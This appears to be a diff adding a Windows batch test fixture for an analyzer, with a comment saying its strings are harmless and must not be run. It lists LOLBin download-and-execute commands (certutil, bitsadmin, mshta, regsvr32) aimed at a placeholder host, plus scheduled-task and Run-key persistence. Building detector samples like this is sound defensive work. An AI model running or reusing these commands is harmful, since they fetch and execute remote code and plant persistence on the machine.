@@ -1,0 +1,8 @@
+@echo off
+rem HARMLESS TEXT FIXTURE for Argos analyzer tests. These strings do nothing; do not execute.
+certutil -urlcache -split -f http://example.invalid/a a.exe
+bitsadmin /transfer j http://example.invalid/a a.exe
+mshta http://example.invalid/a.hta
+regsvr32 /s /n /u /i:http://example.invalid/a.sct scrobj.dll
+schtasks /create /tn Updater /tr notepad.exe /sc onlogon
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Updater /d x.exe
